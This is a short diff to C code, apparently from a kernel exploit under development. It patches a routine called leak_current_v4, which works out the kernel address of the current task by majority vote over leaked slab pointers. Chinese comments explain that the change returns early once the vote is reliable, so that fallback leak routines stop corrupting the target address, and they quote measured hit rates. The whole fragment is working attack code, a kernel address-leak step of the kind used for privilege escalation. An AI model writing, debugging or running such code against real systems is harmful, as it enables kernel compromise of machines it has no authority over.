@@ -1239,6 +1239,15 @@ static int leak_current_v4(void)
         { uint64_t b2 = 0; int c2 = 0;
           for (si = 0; si < sn; si++) if (sc[si] > c2) { c2 = sc[si]; b2 = sv[si]; }
           if (b2) { g_cur = b2; g_slab_cur = b2; }   /* ★2380: 同时存全局，防止被 g_cur=bv 覆盖 */
+          /* ★A666: slab 众数已经足够可信就直接成功返回 —— 之前这里返回 0，
+           * 调用链会继续跑 v2/v1 并把 g_cur 覆盖成垃圾（这就是"靶永远不对"的最后一环）。
+           * 判据：票数 ≥200 且占样本 1% 以上（实测 current 4305/14563 ≈ 30%，第二名仅 123）。*/
+          if (b2 && c2 >= 200) {
+              printf("[+] current=0x%llx (slab vote hits=%d)\n", (unsigned long long)b2, c2);
+              g_cur = b2; g_slab_cur = b2;
+              free(rs);
+              return 1;
+          }
           printf("[slab] distinct=%d cur_guess=0x%llx hits=%d\n",
                  sn, (unsigned long long)b2, c2);
           for (si = 0; si < sn && si < 4; si++)
